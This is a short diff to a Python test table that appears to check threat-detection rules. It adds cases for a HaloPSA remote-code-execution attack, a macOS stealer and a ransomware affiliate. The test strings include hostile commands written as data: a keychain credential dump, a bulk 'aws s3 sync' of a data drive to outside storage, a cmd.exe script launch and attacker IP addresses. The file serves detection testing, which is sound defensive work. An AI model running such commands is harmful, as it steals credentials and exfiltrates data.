@@ -40,6 +40,15 @@ CASES = {
     "trellix_hx_console_access": (["/femex/x"], ["/hx/api/v3/hosts"]),
     "ui_tars_mcp_command_execution": (
         ["node mcp-server-commands --port 8089", "/usr/bin/bash", "c:\\\\windows\\\\system32\\\\cmd.exe", "/mcp"], ["/mcpherson", "/usr/bin/node"]),
+    "halo2shell_halopsa_rce": (
+        ["/api/tickets", "Mozilla/5.0 (halo-fp)", "numa spoof probe", "src=69.8.133.250 ", "c:\\\\halo\\\\wkhtmltoimage.exe"],
+        ["/api/tickets/123", "169.8.133.250", "/api/agent"]),
+    "rpg_stealer_macos": (
+        ["security dump-keychain -d login.keychain-db", "com.apple.systemservices.launcher"],
+        ["com.apple.systemuiserver", "security find-certificate"]),
+    "eclipse_ransomware_affiliate": (
+        ["dst=46.165.212.179 ", "aws s3 sync D:/data s3://x --endpoint-url https://s3.wasabisys.com", "cmd.exe /c C:/ProgramData/b8f3a1c2/pn.cmd"],
+        ["146.165.212.179", "aws s3 sync . s3://mybucket", "aws s3 ls --endpoint-url https://s3.wasabisys.com"]),
     "dataleaks2027_renamed_rclone": ([r"c:\tools\rclone.exe", "2027-dataleaks.at"], [r"c:\temp\svc.exe"]),
 }
 
